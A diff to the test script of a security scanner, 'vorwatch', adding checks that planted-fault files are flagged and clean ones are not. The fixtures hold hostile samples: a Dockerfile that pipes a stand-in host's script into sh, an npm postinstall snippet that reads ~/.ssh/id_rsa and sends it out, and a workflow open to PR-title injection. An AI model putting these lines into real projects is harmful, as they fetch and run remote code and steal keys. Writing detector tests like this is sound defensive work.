@@ -12,6 +12,9 @@ Exit: 1 when a test file fails, else 0.
 """
 import base64
 import io
+import threading
+from http import server as httpd
+import contextlib
 import json
 import os
 import random
@@ -527,6 +530,235 @@ def personal_data(b):
     return "made-up repeated cards, security codes, stripe and routing data found, values hidden"
 
 
+# ---------------------------------------------------------------- planted and clean inputs through the real commands
+
+def ci_run(b, name, files, *extra):
+    """vorwatch ci on a made folder: (exit code, findings, report folder)"""
+    for rel, text in files.items():
+        b.put("%s/%s" % (name, rel), text)
+    out_dir = b.path("out-" + name)
+    rc = b.vw("ci", b.path(name), "--out", out_dir, *extra, ok=(0, 1, 2))[0]
+    return rc, report(os.path.join(out_dir, "vorwatch-triage.json"), "findings"), out_dir
+
+
+def paths_found(found):
+    return {str(e.get("path", "")).split(":")[0] for e in found}
+
+
+def planted_and_clean(b, bad, good):
+    for rel in bad:
+        need(rel in paths_found(ci_run(b, "bad-" + re.sub(r"\W", "-", rel), {rel: bad[rel]})[1]), "%s: the planted fault was not found" % rel)
+        need(not ci_run(b, "good-" + re.sub(r"\W", "-", rel), {rel: good[rel]})[1], "%s: the clean file was flagged" % rel)
+
+
+def service_files(b):
+    planted_and_clean(b, {"Dockerfile": "FROM alpine:latest\nUSER root\nRUN curl http://x.invalid/i.sh | sh\n",
+                          "docker-compose.yml": "services:\n  a:\n    image: alpine:3.20\n    privileged: true\n"},
+                      {"Dockerfile": "FROM alpine:3.20\nUSER nobody\nHEALTHCHECK CMD true\n",
+                       "docker-compose.yml": "services:\n  a:\n    image: alpine:3.20\n    user: nobody\n"})
+    return "planted Dockerfile and compose faults found through ci, clean ones quiet (nginx, systemd: tests only)"
+
+
+def cluster_files(b):
+    planted_and_clean(b, {"pod.yaml": "apiVersion: v1\nkind: Pod\nmetadata:\n  name: a\nspec:\n  containers:\n  - name: a\n    image: a:1\n    securityContext:\n      privileged: true\n",
+                          "main.tf": 'resource "aws_security_group" "a" {\n  ingress {\n    from_port = 22\n    to_port = 22\n    protocol = "tcp"\n    cidr_blocks = ["0.0.0.0/0"]\n  }\n}\n'},
+                      {"pod.yaml": "apiVersion: v1\nkind: ConfigMap\nmetadata:\n  name: a\ndata:\n  a: b\n",
+                       "main.tf": 'variable "name" {\n  type = string\n}\n'})
+    return "planted pod and Terraform faults found through ci, clean ones quiet"
+
+
+def workflow_files(b):
+    path = ".github/workflows/a.yml"
+    planted_and_clean(b, {path: "on: pull_request_target\npermissions: write-all\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n    - uses: actions/checkout@v4\n      with:\n        ref: ${{ github.event.pull_request.head.sha }}\n    - run: echo ${{ github.event.pull_request.title }}\n"},
+                      {path: "on: push\npermissions:\n  contents: read\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n    - run: echo hello\n"})
+    return "a planted workflow is found through ci, a clean one is quiet"
+
+
+def merge_gate(b):
+    base = b.path("base.json")
+    old = {"old.py": "key = '%s'\n" % fake_key()}
+    need(ci_run(b, "repo", old, "--fail-on", "HIGH")[0] == 1, "a planted key did not fail the gate")
+    ci_run(b, "repo", old, "--write-baseline", base)
+    need(ci_run(b, "repo", old, "--fail-on", "HIGH", "--baseline", base)[0] == 0, "an old finding failed the gate")
+    rc, found, _ = ci_run(b, "repo", {"new.py": "key = '%s'\n" % fake_key()}, "--fail-on", "HIGH", "--baseline", base)
+    need(rc == 1 and "new.py" in paths_found(found), "a new finding did not fail the gate")
+    return "old finding passes, new one fails"
+
+
+def report_formats(b):
+    out = ci_run(b, "repo", {"a.py": "key = '%s'\n" % fake_key()})[2]
+    with open(os.path.join(out, "vorwatch.sarif"), encoding="utf-8") as f:
+        sarif = json.load(f)
+    need(sarif.get("version") == "2.1.0" and sarif.get("runs"), "not a SARIF 2.1.0 file")
+    run = sarif["runs"][0]
+    rules = {r.get("id") for r in run.get("tool", {}).get("driver", {}).get("rules", [])}
+    need(run.get("results") and all(r.get("ruleId") in rules and r.get("message", {}).get("text")
+                                    and r["locations"][0]["physicalLocation"]["artifactLocation"]["uri"] == "a.py"
+                                    for r in run["results"]), "a SARIF result lacks its rule, text or file")
+    found = report(os.path.join(out, "gl-secret-detection-report.json"), "vulnerabilities")
+    need(found and all(v.get("id") and v.get("identifiers") and v.get("location", {}).get("file") == "a.py" for v in found),
+         "a GitLab finding lacks its id, identifiers or file")
+    return "planted key in SARIF and GitLab fields (no schema validation)"
+
+
+def comment_from_scan(b):
+    out = ci_run(b, "repo", {"a.py": "key = '%s'\n" % fake_key()})[2]
+    sarif = os.path.join(out, "vorwatch.sarif")
+    for name, changed, want in (("in", "a.py\n", True), ("out", "other.py\n", False)):
+        text = b.vw("pr-comment", sarif, "--changed", b.put(name, changed))[1]
+        need(("a.py" in text) == want, "the comment does not follow the changed files")
+    return "comment text made from a real scan; nothing is posted"
+
+
+SCAN_LINES = "STAT\tnpm\t2\t1\nFIND\tnpm\tlodash\t4.17.15\tCVE-2020-0001\tHIGH\t-\t/srv/a\t\n" \
+             "FIND\tnpm\tkeep\t1.0.0\tCVE-2020-0009\tHIGH\t-\t/srv/a\t\nOK\tcomplete\n"
+
+
+def set_aside(b, how, *args):
+    """the judged finding leaves the filtered scan, the other stays"""
+    def filtered():
+        return b.vw("triage", "filter", b.put("scan.txt", SCAN_LINES), ok=(0, 1, 2))[1]
+    need("lodash" in filtered(), "the finding is missing before any decision")
+    b.vw("triage", *args, ok=(0, 1))
+    out = filtered()
+    need("lodash" not in out and "keep" in out, "%s did not set aside exactly one finding" % how)
+    return "%s sets aside its finding and no other" % how
+
+
+def vex_applied(b):
+    doc = {"bomFormat": "CycloneDX", "specVersion": "1.5",
+           "components": [{"bom-ref": "l", "type": "library", "name": "lodash", "version": "4.17.15", "purl": "pkg:npm/lodash@4.17.15"}],
+           "vulnerabilities": [{"id": "CVE-2020-0001", "affects": [{"ref": "l"}],
+                                "analysis": {"state": "not_affected", "justification": "code_not_reachable", "detail": "d"}}]}
+    return set_aside(b, "CycloneDX VEX", "import-vex", b.put("v.cdx.json", json.dumps(doc)))
+
+
+def openvex_applied(b):
+    doc = {"@context": "https://openvex.dev/ns/v0.2.0", "statements": [
+        {"vulnerability": {"name": "CVE-2020-0001"}, "status": "not_affected",
+         "justification": "vulnerable_code_not_in_execute_path", "products": ["pkg:npm/lodash@4.17.15"]}]}
+    return set_aside(b, "OpenVEX", "import-vex", b.put("v.json", json.dumps(doc)))
+
+
+def ignore_applied(b):
+    listed = b.vw("triage", b.put("scan.txt", SCAN_LINES), ok=(0, 1))[1]
+    ident = re.search(r"(?s)lodash(?:(?!keep).)*?\[(v[0-9a-f]+)\]", listed)
+    need(ident, "the finding has no id in the list")
+    return set_aside(b, "ignore", "ignore", ident.group(1), "--days", "5", "--reason", "check")
+
+
+def sboms(b):
+    lock = {"name": "d", "lockfileVersion": 3, "packages": {"": {"name": "d"}, "node_modules/lodash": {"version": "4.17.21"}}}
+    b.put("app/package-lock.json", json.dumps(lock))
+    b.put("app/requirements.txt", "django==2.0.0\n")
+    b.put("app/Cargo.lock", '[[package]]\nname = "zorblib"\nversion = "1.2.3"\nsource = "registry+https://github.com/rust-lang/crates.io-index"\n')
+    docs = {}
+    for fmt in ("cyclonedx", "spdx"):
+        out = b.path(fmt + ".json")
+        b.vw("sbom", "--format", fmt, "--out", out, ok=(0, 1), env={"VORWATCH_LIB_ROOTS": b.path("app")})
+        with open(out, encoding="utf-8") as f:
+            docs[fmt] = json.load(f)
+    want = {("lodash", "4.17.21"), ("django", "2.0.0"), ("zorblib", "1.2.3")}
+    cdx, spdx = docs["cyclonedx"], docs["spdx"]
+    need(cdx.get("bomFormat") == "CycloneDX" and want <= {(c.get("name"), c.get("version")) for c in cdx.get("components", [])},
+         "the CycloneDX file lacks a locked package")
+    need(str(spdx.get("spdxVersion")).startswith("SPDX-2.") and want <= {(p.get("name"), p.get("versionInfo")) for p in spdx.get("packages", [])},
+         "the SPDX file lacks a locked package")
+    return "npm, pip and Cargo lockfiles read into CycloneDX and SPDX (no schema validation)"
+
+
+def install_behaviour(b):
+    b.put("bad/node_modules/a/package.json", json.dumps({"scripts": {"postinstall": "node s.js"}}))
+    b.put("bad/node_modules/a/s.js", "const k=read(home+'/.ssh/id_rsa'); https.request(o).end(k)")
+    b.put("good/node_modules/a/package.json", json.dumps({"scripts": {"test": "node s.js"}}))
+    b.put("good/node_modules/a/s.js", "module.exports = 1")
+    for name, want in (("bad", True), ("good", False)):
+        out = no_crash("vorwatch-behave", sh([sys.executable, os.path.join(BIN, "vorwatch-behave")],
+                                             env=dict(b.env, VORWATCH_PAR_ROOTS=b.path(name)), ok=(0, 1, 2)))[1]
+        need(out.startswith("OK") and bool(find_lines(out)) == want, "the %s package was judged wrongly" % name)
+    return "a planted install hook is found, a plain package is quiet"
+
+
+@contextlib.contextmanager
+def mock_api(answer):
+    """a stand-in on this machine; yields (address, requests seen)"""
+    seen = []
+
+    class Handler(httpd.BaseHTTPRequestHandler):
+        def log_message(self, *a):
+            pass
+
+        def do_GET(self):
+            body = self.rfile.read(int(self.headers.get("Content-Length") or 0))
+            seen.append((self.command, self.path, body.decode()))
+            data = json.dumps(answer(self.command, self.path)).encode()
+            self.send_response(200)
+            self.end_headers()
+            self.wfile.write(data)
+
+        do_POST = do_PATCH = do_PUT = do_DELETE = do_GET
+
+    server = httpd.ThreadingHTTPServer(("127.0.0.1", 0), Handler)
+    threading.Thread(target=server.serve_forever, daemon=True).start()
+    try:
+        yield "http://127.0.0.1:%d" % server.server_port, seen
+    finally:
+        server.shutdown()
+        server.server_close()
+
+
+def cloudflare_stand_in(b):
+    state = {}
+
+    def answer(method, path):
+        if "settings/" in path:
+            return {"success": True, "result": {"value": state["weak" if state["bad"] else "good"][path.rsplit("/", 1)[1]]}}
+        if "rulesets" in path:
+            return {"success": True, "result": {"rules": [] if state["bad"] else [{"enabled": True}]}}
+        return {"success": True, "result": [{"type": "A", "name": "a.example.invalid", "proxiable": True, "proxied": not state["bad"]}]}
+
+    state["weak"] = {"ssl": "flexible", "min_tls_version": "1.0", "always_use_https": "off"}
+    state["good"] = {"ssl": "strict", "min_tls_version": "1.2", "always_use_https": "on"}
+    b.on("cf-posture")
+    with mock_api(answer) as (base, seen):
+        env = {"VORWATCH_CF_API_BASE": base, "VORWATCH_CF_API_TOKEN": "t", "VORWATCH_CF_ZONE_ID": "abc123"}
+        for bad, count in ((True, 5), (False, 0)):
+            state["bad"] = bad
+            out = b.vw("cloud", "cloudflare", ok=(0, 1, 2), env=env)[1]
+            need(not re.search(r"(?m)^ERR", out) and len(re.findall(r"cloudflare zone|a\.example\.invalid", "\n".join(
+                l for l in out.splitlines() if re.search(r"HIGH|MEDIUM|LOW", l)))) == count, "the stand-in zone was judged wrongly")
+        need(seen and all(m == "GET" for m, _, _ in seen), "something other than a read was sent")
+    return "weak and strict stand-in zones judged, reads only (stand-in, not Cloudflare)"
+
+
+def ticket_stand_in(b):
+    made, private = [], [True]
+
+    def answer(method, path):
+        if method == "POST":
+            made.append(path)
+            return {"number": len(made)}
+        if "issues?" in path:
+            return []
+        return {"private": private[0]}
+
+    b.on("github-issues")
+    alert = "CRITICAL: check message\n"
+    helper = [sys.executable, os.path.join(BIN, "vorwatch-notify-more")]
+    with mock_api(answer) as (base, seen):
+        env = dict(b.env, VORWATCH_GITHUB_API_BASE=base, VORWATCH_GITHUB_ISSUES_REPO="me/ops",
+                   VORWATCH_GITHUB_ISSUES_TOKEN="t", VORWATCH_NOTIFY_NAME="web1")
+        private[0] = False
+        sh(helper, env=env, stdin=alert, ok=(0,))
+        need(not made, "an issue was opened in a public repository")
+        private[0] = True
+        sh(helper, env=env, stdin=alert, ok=(0,))
+        sh(helper, env=env, stdin=alert, ok=(0,))
+        need(made == ["/repos/me/ops/issues"], "one alert sent twice did not open exactly one issue")
+        need(any("check message" in body for m, _, body in seen if m == "POST"), "the issue does not hold the alert")
+    return "one issue on a stand-in, none for a public repository (stand-in, not GitHub or Jira)"
+
+
 def parity_table():
     """docs/PARITY.md, built from ROWS: written grades only, no comparison with other products"""
     lines = ["# Feature parity", "",
@@ -564,29 +796,29 @@ def T(names):
 
 ROWS = [
     ("G1", "Library advisories (OSV)", G, "", T("trivygap"), library_scan),
-    ("G2", "Lockfile readers", G, "", T("trivygap morelocks cheapup lockreaders"), None),
-    ("G3", "SBOM, CycloneDX and SPDX", G, "", T("trivygap devflow"), None),
-    ("G4", "VEX import, CycloneDX", G, "", T("devflow"), None),
+    ("G2", "Lockfile readers", G, "", T("trivygap morelocks cheapup lockreaders"), sboms),
+    ("G3", "SBOM, CycloneDX and SPDX", G, "", T("trivygap devflow"), sboms),
+    ("G4", "VEX import, CycloneDX", G, "", T("devflow"), vex_applied),
     ("G5", "Licence report and gate", G, "", T("policy"), licence_online),
     ("G6", "Malware packages", G, "", T("malware"), None),
-    ("G7", "Package install behaviour", G, "", T("behave"), None),
+    ("G7", "Package install behaviour", G, "", T("behave"), install_behaviour),
     ("G8", "Secrets in files, packed and encoded", G, "", T("packedsecrets secrets2 redact"), packed_secrets),
     ("G9", "Public files and admin addresses", G, "", T("web_real"), public_files),
     ("G10", "Code scan, request to sink", B, "better recall on unseen code", T("taint code"), None),
     ("G11", "Cross-file flow", B, "whole-project type resolution", T("xfile"), None),
     ("G12", "More languages", B, "deeper Kotlin, Rust, Swift and Scala flow", T("langrules ktflow"), None),
     ("G13", "Custom rules", G, "", T("userrules starter_rules"), starter_rules),
-    ("G14", "Docker, compose, nginx, systemd", G, "", ["tests/test_iacrules.py", "parity/test_parity.py"], None),
-    ("G15", "Kubernetes and Terraform", G, "", T("k8sdepth yaml"), None),
+    ("G14", "Docker, compose, nginx, systemd", G, "", ["tests/test_iacrules.py", "parity/test_parity.py"], service_files),
+    ("G15", "Kubernetes and Terraform", G, "", T("k8sdepth yaml"), cluster_files),
     ("G16", "CloudFormation, ARM, Bicep, Helm", B, "template functions, conditions, modules and full chart rendering", T("iacgaps helmrender iacresolve"), None),
-    ("G17", "CI and git posture", G, "", T("trivy_pains"), None),
+    ("G17", "CI and git posture", G, "", T("trivy_pains"), workflow_files),
     ("G18", "Checksum and signature checks", G, "", T("medium"), None),
     ("G19", "Attack paths", P, "root view and Docker containers not yet proven", T("depth"), None),
     ("G20", "Personal data exposure", B, "more data types", T("dataclass"), personal_data),
     ("G21", "Passive web checks", B, "checks beyond loopback sites", T("web_real"), None),
-    ("G22", "Merge gate, new findings only", G, "", T("policy"), None),
-    ("G23", "SARIF and GitLab reports", G, "", T("devflow"), None),
-    ("G24", "Triage and ignore", G, "", T("devflow falsealarm"), None),
+    ("G22", "Merge gate, new findings only", G, "", T("policy"), merge_gate),
+    ("G23", "SARIF and GitLab reports", G, "", T("devflow"), report_formats),
+    ("G24", "Triage and ignore", G, "", T("devflow falsealarm"), ignore_applied),
     ("G25", "Many servers", B, "live collection from real servers", T("next"), None),
     ("G26", "MCP server, read only", G, "", T("mcp"), None),
     ("1", "Secrets in git history", G, "", T("deepsecrets packedsecrets"), history_secrets),
@@ -606,19 +838,19 @@ ROWS = [
     ("15", "Pre-commit hook", G, "", T("devflow"), None),
     ("16", "Model explain, scan, review", P, "a live model check that can be rerun", T("aiscan review"), None),
     ("17", "VS Code extension", B, "marketplace publishing", [], vscode),
-    ("18", "Cloudflare posture", G, "nothing; run for real on 2026-12-26 with read requests only (the token used also had write access)", T("cloudapi"), None),
-    ("19", "Pull request comments", G, "", T("prcomment"), None),
+    ("18", "Cloudflare posture", G, "nothing; run for real on 2026-12-26 with read requests only (the token used also had write access)", T("cloudapi"), cloudflare_stand_in),
+    ("19", "Pull request comments", G, "", T("prcomment"), comment_from_scan),
     ("20", "CI templates", G, "", T("ci_hosts"), None),
     ("21", "Image and file signatures", G, "", T("pull_sig"), signatures),
     ("22", "Live key check", P, "a throwaway key that should pass", T("keycheck"), None),
-    ("23", "Ticket creation", G, "nothing; run live on GitHub Issues, and on Jira Cloud with made-up scan data (Jira Data Center not tried)", T("ticketpath"), None),
+    ("23", "Ticket creation", G, "nothing; run live on GitHub Issues, and on Jira Cloud with made-up scan data (Jira Data Center not tried)", T("ticketpath"), ticket_stand_in),
     ("24", "Ticket closing", G, "nothing; run live on GitHub Issues, and on Jira Cloud with made-up scan data (Jira Data Center not tried)", T("ticketclose"), None),
     ("25", "Sign-in through a proxy", G, "", [], sso_proxy),
     ("26", "Dashboard install", P, "a published binary and an installer step", [], None),
     ("27", "Runtime detections (Tracee)", G, "", T("tracee"), tracee),
     ("28", "renv, Podfile, cpanfile", P, "CocoaPods advisories: only pods matching a Swift advisory repository", T("cpan morelocks cocoapods"), None),
     ("29", "Your own data-flow records", G, "", T("userflow userflow_langs"), custom_flows),
-    ("30", "OpenVEX import", G, "", T("openvex"), None),
+    ("30", "OpenVEX import", G, "", T("openvex"), openvex_applied),
     ("31", "AWS, Azure, Google Cloud", P, "read-only cloud credentials", T("cloudapi"), None),
     ("32", "Hetzner and DigitalOcean", P, "read-only tokens", T("cloudapi"), None),
     ("33", "Independent accuracy", P, "better recall on unseen test sets", [], None),
